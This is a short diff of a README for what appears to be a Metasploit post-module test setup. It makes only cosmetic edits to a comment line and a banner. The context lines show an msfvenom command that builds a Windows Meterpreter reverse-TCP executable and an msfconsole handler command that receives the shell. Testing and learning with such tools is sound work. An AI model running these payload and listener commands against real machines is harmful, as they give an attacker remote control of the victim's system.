@@ -31,7 +31,7 @@
       sudo msfvenom -p windows/meterpreter/reverse_tcp LHOST=192.168.1.11 LPORT=666 -f exe -o binary.exe
   
   
-- start one multi-handler to recive the connection back (remmenber to input your ip adrress into LHOST=)
+- start multi-handler to recive the connection back (remmenber to input your ip adrress into LHOST=)
 
       sudo msfconsole -q -x 'use exploit/multi/handler; set payload windows/meterpreter/reverse_tcp; set LHOST 192.168.1.11; set LPORT 666; exploit'
   
@@ -41,7 +41,7 @@
 
 <br /><br /><br />
 
-  ####################################### TEST POST-MODULE #######################################
+  ################################### TEST POST-MODULE ###################################
   
 ## WARNING: We need to use allways double 'backslash' when setting windows paths.
 
